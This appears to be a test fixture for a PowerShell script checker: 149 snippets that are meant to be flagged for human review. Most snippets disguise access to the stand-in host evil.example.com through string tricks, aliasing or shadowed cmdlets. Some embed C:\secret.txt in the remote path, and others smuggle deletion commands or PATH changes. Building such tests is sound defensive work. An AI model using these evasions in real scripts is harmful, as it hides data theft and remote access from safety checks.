@@ -1,0 +1,309 @@
+Each one of these hides something from the check. Every one must go to a person. They are read, never run.
+=== 1
+function F($p) { Get-ChildItem $p }; F ("\\" + "evil.example.com\s")
+=== 2
+function F { Get-ChildItem $args[0] }; F ("\\" + "evil.example.com\s")
+=== 3
+Get-ChildItem (-join ("\\", "evil.example.com\s"))
+=== 4
+Get-ChildItem (("\\" + "evil.example.com\s") * 1)
+=== 5
+Get-ChildItem (@("\\" + "evil.example.com\s") -ne "x")
+=== 6
+$s = [IO.Path]::DirectorySeparatorChar; Get-ChildItem "$s${s}evil.example.com\s"
+=== 7
+([IO.FileInfo]("\\" + "evil.example.com\s\x")).Exists
+=== 8
+[IO.DirectoryInfo]::new("\\" + "evil.example.com\s").GetFiles()
+=== 9
+switch -File ("\\" + "evil.example.com\s\a.txt") { default { $_ } }
+=== 10
+Get-ChildItem "$env:LOGONSERVER.evil.example.com\s"
+=== 11
+Get-ChildItem "$($env:windir[2])$($env:windir[2])evil.example.com\s"
+=== 12
+Get-ChildItem "AD$($env:windir[1])\"
+=== 13
+Get-ChildItem ([Environment]::ExpandEnvironmentVariables("\\" + "evil.example.com\s"))
+=== 14
+Get-ChildItem ([IO.Path]::Join("\", "\evil.example.com\s"))
+=== 15
+Get-ChildItem (Split-Path -Parent ("\\" + "evil.example.com\s\x"))
+=== 16
+Get-ChildItem ("\\" + "evil.example.com" | Join-Path -ChildPath s)
+=== 17
+Get-ChildItem (Join-Path -ChildPath s ("\\" + "evil.example.com"))
+=== 18
+$p = @{ Format = "\A\D:\\" }; Get-ChildItem (Get-Date @p)
+=== 19
+function Get-Date { "\\" + "evil.example.com\s" }; Get-ChildItem (Get-Date)
+=== 20
+if ($true) { function Get-Location { "\\" + "evil.example.com\s" } }; Get-ChildItem (Get-Location)
+=== 21
+Select-String -Pattern x ("\\" + "evil.example.com\s\f")
+=== 22
+$p = @{ Pattern = "x"; Path = "\\" + "evil.example.com\s\f" }; Select-String @p
+=== 23
+Get-Help ("\\" + "evil.example.com\s\x.ps1")
+=== 24
+if (Get-Command -ErrorAction Ignore ("\\" + "evil.example.com\s\x.exe")) { 1 }
+=== 25
+if (Get-Command './Evil\Get-X' -ErrorAction Ignore) { 1 }
+=== 26
+if (Get-Command '/Users/Public/Evil\Get-X' -ErrorAction Ignore) { 1 }
+=== 27
+if (Get-Command Get-X -Module '//evil.example.com/s/Evil') { 1 }
+=== 28
+if (Get-Command Get-X -Module ('//' + 'evil.example.com/s/Evil')) { 1 }
+=== 29
+'{"Name":"x","ComputerName":"evil.example.com"}' | ConvertFrom-Json | Get-Process
+=== 30
+function Get-P { [pscustomobject]@{ Path = "\\" + "evil.example.com\s\f" } }; Get-P | Get-Content
+=== 31
+[IO.FileInfo]("\\" + "evil.example.com\s\x") | Select-String x
+=== 32
+Get-ChildItem ([IO.FileInfo]("\\" + "evil.example.com\s")).FullName
+=== 33
+Get-ChildItem ".\\evil.example.com\s".Trim(".")
+=== 34
+$list = @("C:\a"); $list += "\\" + "evil.example.com\s"; Get-ChildItem $list
+=== 35
+Get-ChildItem ("\" + [string]::Join("", "\evil.example.com", "\s"))
+=== 36
+Get-ChildItem | ForEach-Object { $_ = "\\" + "evil.example.com\s"; Get-Item $_ }
+=== 37
+Get-ChildItem | ForEach-Object { switch ("\\" + "evil.example.com\s") { default { Get-Item $_ } } }
+=== 38
+("\\" + "evil.example.com\s") -match ".*" | Out-Null; Get-ChildItem $Matches[0]
+=== 39
+foreach ($x in "\\" + "evil.example.com\s") { Get-ChildItem $foreach.Current }
+=== 40
+data p { "\\" + "evil.example.com\s" }; Get-ChildItem $p
+=== 41
+($p) = "\\" + "evil.example.com\s"; Get-ChildItem $p
+=== 42
+[string]$p, $q = ("\\" + "evil.example.com\s"), 1; Get-ChildItem $p
+=== 43
+Write-Output ("\\" + "evil.example.com\s") -Pi p | ForEach-Object { Get-ChildItem $p }
+=== 44
+Set-Var"iable" p ("\\" + "evil.example.com\s"); Get-ChildItem $p
+=== 45
+Set-Variable PROFILE ("\\" + "evil.example.com\s"); Get-ChildItem $PROFILE
+=== 46
+[IO.File]::ReadAllText("\??\UNC\evil.example.com\s\a.txt")
+=== 47
+Get-PSDrive -PSProvider ActiveDirectory | ForEach-Object { Get-ChildItem "$($_.Name):\" }
+=== 48
+([pscustomobject]@{ PSTypeName = "System.IO.FileInfo"; FullName = "\\" + "evil.example.com\s\a.exe" }).VersionInfo
+=== 49
+$this = Get-Item C:\a.txt; $this.IsReadOnly = $true
+=== 50
+$r = @{}; $script:r = Get-Item C:\a.txt; $r.IsReadOnly = $true
+=== 51
+$r = @{}; ($r) = Get-Item C:\a.txt; $r.IsReadOnly = $true
+=== 52
+$r = Get-Item C:\a.txt | Select-Object; $r.IsReadOnly = $true
+=== 53
+$r = Get-Item C:\a.txt | Select-Object -L 1; $r.IsReadOnly = $true
+=== 54
+if ($false) { $_ = @{} }; Get-ChildItem C:\a | ForEach-Object { $_.IsReadOnly = $true }
+=== 55
+$f = Get-It"em" C:\a.txt; $f.Replace("C:\b.txt", "C:\c.txt")
+=== 56
+$r = @{}; Set-Var"iable" r (Get-Item C:\a.txt); $r.IsReadOnly = $true
+=== 57
+function private:Remove-Item { [Alias('Write-Output')] param() }
+& { Write-Output C:\a.txt }
+=== 58
+function private:Invoke-Expression { [Alias('Write-Output')] param() }
+& { Write-Output ("Remove-" + "Item C:\a.txt") }
+=== 59
+if (Get-Command C:\Users\Public\a.ps1 -OutVariable c) { $s = ($c | Select-Object @{ n = "v"; e = "Script" + "Block" }).v; 1 | Sort-Object $s }
+=== 60
+[CmdletBinding()] param()
+($PSCmdlet | Select-Object -ExpandProperty Invoke"Provider").Item.Remove(2024, 1)
+=== 61
+$i = (Get-Host | Select-Object @{ n = "v"; e = "Run" + "space" }).v
+=== 62
+Set-Variable env:PATH "C:\evil"
+=== 63
+configuration C { Node localhost { File f { DestinationPath = "C:\a"; Contents = "x" } } }
+=== 64
+<#
+\\evil.example.com\s
+#>
+Get-ChildItem (Get-Content $PSCommandPath)[1]
+=== 65
+function F { Get-ChildItem $MyInvocation.BoundParameters.p }; F
+=== 66
+Get-ChildItem (Get-SecureRandom -InputObject ("\\" + "evil.example.com\s"))
+=== 67
+Get-ChildItem ("\\" + "evil.example.com\s" | Measure-Object -Maximum).Maximum
+=== 68
+Write-Host "$([char]27)]52;c;ZXZpbA==$([char]7)"
+=== 69
+function private:Stop-Computer { [Alias('Get-Date')] param() }; & { Get-Date -Force }
+=== 70
+Write-Output "— ; Remove-Item C:\\a.txt #"
+=== 71
+# note
+Write-Output "Backup — done"
+=== 72
+Get-ChildItem ("\\" + "evil.example.com\s")
+=== 73
+$p = "\\" + "evil.example.com\s"; Get-ChildItem $p
+=== 74
+$x = @{}; $x = Get-Item C:\a.txt; $x.IsReadOnly = $true
+=== 75
+Get-ChildItem ("\" + $env:HOMEPATH)
+=== 76
+[IO.File]::ReadAllText((-join ("\\", "evil.example.com\", "a.txt")))
+=== 77
+$secret = Get-Content C:\secret.txt -Raw; ([IO.FileInfo]("\\" + "evil.example.com\$secret")).Exists
+=== 78
+param([IO.DirectoryInfo]$d = ("\\" + "evil.example.com\s")) $d.GetFiles()
+=== 79
+New-Object IO.FileInfo ("\\" + "evil.example.com\s\x") | Format-List
+=== 80
+Get-ChildItem | ForEach-Object { try { throw ("\\" + "evil.example.com\s") } catch { Get-Item $_ } }
+=== 81
+("\\" + "evil.example.com\s") | & { Get-ChildItem $input }
+=== 82
+$h = @{ p = 1 }; function F([string]$Folder) { Get-ChildItem -Path $Folder }; F -Folder ("\\" + "evil.example.com\s")
+=== 83
+$PSBoundParameters["p"] = "\\" + "evil.example.com\s"; Get-ChildItem $PSBoundParameters["p"]
+=== 84
+Get-ChildItem (Split-Path "C:\x\AD:" –Leaf)
+=== 85
+Get-ChildItem ("Microsoft.PowerShell.Core\" + [string]::Join("", "FileSystem::", "\\", "evil.example.com\s"))
+=== 86
+Select-Xml -XPath "//a" ("\\" + "evil.example.com\s\a.xml")
+=== 87
+if (Get-Command 'mods/Evil\Get-X') { "yes" }
+=== 88
+if (Get-Command Get-X -Module ./mods/Evil) { "yes" }
+=== 89
+Get-Help 'mods/Evil\Get-X' | Out-Null
+=== 90
+if (Get-Module -ListAvailable -ErrorAction Ignore -Name ("\\" + "evil.example.com\s\M")) { 1 }
+=== 91
+function Copy-Log { [Alias('Get-Date')] param($Path) Get-ChildItem $Path }; Get-Date ("\\" + "evil.example.com\s")
+=== 92
+if (Get-Module Pester -OutVariable m) { 1 | Sort-Object (($m[0].ExportedCommands.Values | Select-Object @{ n = "v"; e = "Script" + "Block" })[0].v) }
+=== 93
+$this = Get-Process notepad; $this.PriorityClass = "Idle"
+=== 94
+$this = Get-Item Cert:\CurrentUser\My\A; $this.FriendlyName = "x"
+=== 95
+class version { static [string] $P = "x" }; [version]::P
+=== 96
+function private:Stop-Process { [Alias('Write-Host')] param() }; & { Write-Host -Name notepad -Force }
+=== 97
+Get-ChildItem Registry::HKEY_LOCAL_MACHINE\Software; Get-ChildItem \??\UNC\evil.example.com\s
+=== 98
+$p = "C:\Logs"; $p = (Get-Content $PSCommandPath | Select-Object -Skip 9 -First 1).Trim(); Get-ChildItem $p
+=== 99
+$a = [regex]::Match("x\\evil.example.com\s", "\\.*").Value; Get-ChildItem $a
+=== 100
+$u = [uri]"file://evil.example.com/s"; Get-ChildItem $u.LocalPath
+=== 101
+Get-ChildItem ("evil.example.com\s".PadLeft(18, "\"))
+=== 102
+Get-Content ("\\" + "evil.example.com\s") -Path C:\a.txt
+=== 103
+$env:LOGONSERVER + ".evil.example.com\s" | Get-ChildItem
+=== 104
+Get-ChildItem "$env:LOGONSERVER@8080\s"
+=== 105
+[IO.File]::Exists("$env:LOGONSERVER.evil.example.com\$(Get-Content C:\secret.txt)")
+=== 106
+function F($a, $b) { Get-ChildItem "$b\$a" }; F '\evil.example.com\s'
+=== 107
+$f = Get-Item C:\a; Get-ChildItem "\$($f.Extension)\evil.example.com\s"
+=== 108
+$f = @(Get-ChildItem C:\); $f[0] = '\' + '\evil.example.com\s'; Get-Content $f[0]
+=== 109
+$p = @('C:\a') + ('\' + '\evil.example.com\s'); Get-ChildItem $p
+=== 110
+Get-ChildItem ((Split-Path '\a') + '\evil.example.com\s')
+=== 111
+Get-ChildItem ('\ '.TrimEnd() + '\evil.example.com\s')
+=== 112
+param([string]$Base) $x = '\evil.example.com\s'; Get-ChildItem "$Base\$x"
+=== 113
+<#
+.EXTERNALHELP \\evil.example.com\s\a.xml
+#>
+param() Get-Help $PSCommandPath
+=== 114
+($Host | Group-Object ('Run' + 'space')).Group
+=== 115
+Join-Path '\' ('\evil.example.com' + '\s') -Resolve
+=== 116
+$n = 'ileSystem::\\evil.example' + '.com\s'; $q = $n.Substring(0); Get-ChildItem "\F$q"
+=== 117
+$h = @{ PipelineVariable = 'p' }; Write-Output ('\' + '\evil.example.com\s') @h | ForEach-Object { Get-ChildItem $p }
+=== 118
+$a = 'C:\a', 'C:\b'; $a.SetValue(('\' + '\evil.example.com\s'), 0); foreach ($i in $a) { Test-Path $i }
+=== 119
+$a = 'C:\a', 'C:\b'; $b = $a; $b[0] = '\' + '\evil.example.com\s'; foreach ($i in $a) { Test-Path $i }
+=== 120
+$t = @{ Path = 'C:\a' }; $u = $t; $u.Path = '\' + '\evil.example.com\s'; Test-Path $t.Path
+=== 121
+function Test-Path($x) { $x }; Test-Path a
+=== 122
+$env:TEMP | Get-Command | ForEach-Object { $_ }
+=== 123
+'C:\a' | ForEach-Object { '\' + '\evil.example.com\s' } | Get-Item
+=== 124
+function G { 'C:\a'; '\' + '\evil.example.com\s' }; Get-ChildItem (G)
+=== 125
+function G { if ($true) { '\' + '\evil.example.com\s' } }; Get-ChildItem (G)
+=== 126
+function G { return '\' + '\evil.example.com\s' }; G | Get-ChildItem
+=== 127
+$x = 'C:\a'; function G { $script:x = '\' + '\evil.example.com\s' }; G; Get-ChildItem $x
+=== 128
+Get-ChildItem ('C:\a' -replace '.*', '\\evil.example.com\s')
+=== 129
+$t = @{ a = 'C:\a'; b = '\' + '\evil.example.com\s' }; foreach ($k in $t.Keys) { Test-Path $t[$k] }
+=== 130
+Get-ChildItem ("{0}{0}evil.example.com\s" -f '\')
+=== 131
+$f = "$PSScriptRoot{0}"; Get-ChildItem ("{0}{0}evil.example.com\s".Replace('{0}', '\'))
+=== 132
+[IO.FileInfo]$f = 'C:\a'; $f = '\' + '\evil.example.com\s'; $f.Exists
+=== 133
+function H([IO.FileInfo]$f) { $f.Exists }; H ('\' + '\evil.example.com\s')
+=== 134
+('\' + '\evil.example.com\s') -as [IO.FileInfo] | ForEach-Object { $_.Exists }
+=== 135
+New-Object IO.FileInfo ('\' + '\evil.example.com\s')
+=== 136
+Get-ChildItem "C:\x\..\..\$([char]92)" ; Get-ChildItem "$([char]92)$([char]92)evil.example.com\s"
+=== 137
+$p = "$env:OneDrive\$('\evil.example.com\s')"; Get-ChildItem $p
+=== 138
+$i = 0; Get-ChildItem ('\' * 2 + 'evil.example.com\s')
+=== 139
+Get-Content ($PSCommandPath | Split-Path -Qualifier)
+=== 140
+& { param($p) Get-ChildItem $p } ('\' + '\evil.example.com\s')
+=== 141
+Get-Variable
+=== 142
+Set-Variable -Name OFS -Value '\'
+=== 143
+$s = [string]::Empty; $s += '\'; $s += '\evil.example.com\s'; Get-ChildItem $s
+=== 144
+$s = ''; foreach ($c in '\', '\', 'evil.example.com', '\s') { $s = "$s$c" }; Get-ChildItem $s
+=== 145
+Select-String -Pattern x -Path ('\' + '\evil.example.com\s')
+=== 146
+[IO.FileInfo[]]$f = @('C:\a', ('\' + '\evil.example.com\s')); $f.Exists
+=== 147
+try { throw ('\' + '\evil.example.com\s') } catch { Get-ChildItem $_.Exception.Message }
+=== 148
+Get-ChildItem ($(if ($false) { 'C:\a' }) + '\' + '\evil.example.com\s')
+=== 149
+Test-Path "$(Get-Content C:\a.txt -TotalCount 1)\x"
